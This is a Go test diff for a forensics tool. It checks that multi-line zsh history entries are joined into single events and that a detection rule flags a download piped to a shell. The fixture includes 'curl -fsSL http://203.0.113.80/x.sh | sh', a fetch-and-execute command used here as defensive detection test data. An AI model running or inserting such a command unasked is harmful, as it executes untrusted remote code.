@@ -79,6 +79,50 @@ func TestShellHistory(t *testing.T) {
 	wantFields(t, zsh[0], map[string]string{"command": "sudo -i", "user": "root", TimeField: TimeRecorded})
 	wantFields(t, zsh[1], map[string]string{"command": "echo a;echo b"})
 	wantFields(t, zsh[2], map[string]string{"command": "plain line", TimeField: TimeFileChange})
+
+	// The lines below were written by zsh 5.9: a typed continuation, then a here document.
+	several := ": 1794878248:0;curl -fsSL http://203.0.113.80/x.sh \\\\\n| sh\n" +
+		": 1794878249:0;cat <<EOF\\\nline one\\\nEOF\n: 1794878250:0;exit\n"
+	joined, _ := parseArtifact(KindHistory, "Users/aiko/.zsh_history", several)
+	if len(joined) != 3 {
+		t.Fatalf("%d events from three commands", len(joined))
+	}
+	wantFields(t, joined[0], map[string]string{"command": "curl -fsSL http://203.0.113.80/x.sh | sh", TimeField: TimeRecorded})
+	// Events keep no line breaks: each is a space, as for every value of an artifact.
+	wantFields(t, joined[1], map[string]string{"command": "cat <<EOF line one EOF"})
+	wantFields(t, joined[2], map[string]string{"command": "exit"})
+	if joined[1].Ref != "Users/aiko/.zsh_history:3" || !joined[1].Time.Equal(time.Unix(1794878249, 0)) {
+		t.Errorf("the here document is at %s, %v", joined[1].Ref, joined[1].Time)
+	}
+
+	// A file that ends inside a command still gives it, and bash lines are never joined.
+	open, _ := parseArtifact(KindHistory, "Users/aiko/.zsh_sessions/5E1C.history", "echo a\\\n")
+	wantFields(t, open[0], map[string]string{"command": "echo a"})
+	bashLines, _ := parseArtifact(KindHistory, "home/aiko/.bash_history", "echo a\\\necho b\n")
+	if len(bashLines) != 2 {
+		t.Errorf("bash gave %d events", len(bashLines))
+	}
+
+	// One broken entry is cut after the limit; what follows starts a new command.
+	long, _ := parseArtifact(KindHistory, "root/.zsh_history", strings.Repeat("x\\\n", maxHistoryLines+5)+"id\n")
+	if last := long[len(long)-1]; len(long) != 2 || !strings.HasSuffix(last.Fields["command"], " id") {
+		t.Errorf("%d events, the last is %q", len(long), last.Fields["command"])
+	}
+}
+
+func TestHistoryRuleSeesJoinedCommand(t *testing.T) {
+	set, err := rules.BuiltinForensics()
+	if err != nil {
+		t.Fatal(err)
+	}
+	events, _ := parseArtifact(KindHistory, "Users/aiko/.zsh_history", ": 1794878248:0;curl -fsSL http://203.0.113.80/x.sh \\\\\n| sh\n")
+	fired := false
+	for _, alert := range set.Evaluate(events).Alerts {
+		fired = fired || alert.Rule.Name == "forensics_history_download_exec"
+	}
+	if !fired {
+		t.Error("a download piped to a shell on the next line gave no alert")
+	}
 }
 
 func TestSystemdUnits(t *testing.T) {
